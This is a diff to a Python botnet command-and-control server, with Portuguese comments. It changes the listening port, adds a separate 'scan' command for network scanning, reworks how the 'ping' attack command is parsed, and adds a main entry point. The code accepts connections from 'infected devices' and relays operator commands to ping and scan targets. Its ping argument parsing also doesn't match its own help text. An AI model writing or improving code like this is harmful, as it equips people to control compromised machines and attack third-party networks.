@@ -39,7 +39,7 @@ def aceitarConexoes(server):
 # Função para estabelecer a conexão e enviar comandos aos dispositivos infectados
 def main():
     host = '0.0.0.0'
-    port = 4444
+    port = 44444
     server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     server.bind((host, port))
     server.listen(9)
@@ -61,12 +61,11 @@ def main():
             conexoes.clear()
             enderecos.clear()
             print("Lista de dispositivos conectados limpa.")
-        if comando.lower() == "ping":
+        if comando.split()[0].lower() == "ping":
             alvo = comando.split()[1]
             count = int(comando.split()[3])
             interval = int(comando.split()[5])
             timeout = int(comando.split()[7])
-            scanNetwork(alvo)
             pingDevice(comando, alvo, count, interval, timeout)
         if comando.lower() == "help":
             print("Comandos disponíveis:")
@@ -74,6 +73,9 @@ def main():
             print("limpar - Limpa a lista de dispositivos conectados")
             print("ping -a <alvo> -c <count> -i <interval> -t <timeout> -s <source>")
             print("sair - Encerra o servidor de comando e controle")
+        if comando.split()[0].lower() == "scan":
+            alvo = comando.split()[1]
+            scanNetwork(alvo)
 
         for conn in conexoes:
             try:
@@ -104,3 +106,6 @@ def pingDevice(comando, alvo, count, interval, timeout):
                         print(f"Ping para {alvo}: {resposta.packets_received}/{resposta.packets_sent} pacotes recebidos, tempo médio de resposta: {resposta.avg_rtt} ms")
                     except:
                         print(f"Erro ao enviar ping para {alvo}")
+
+if __name__ == "__main__":
+    main()
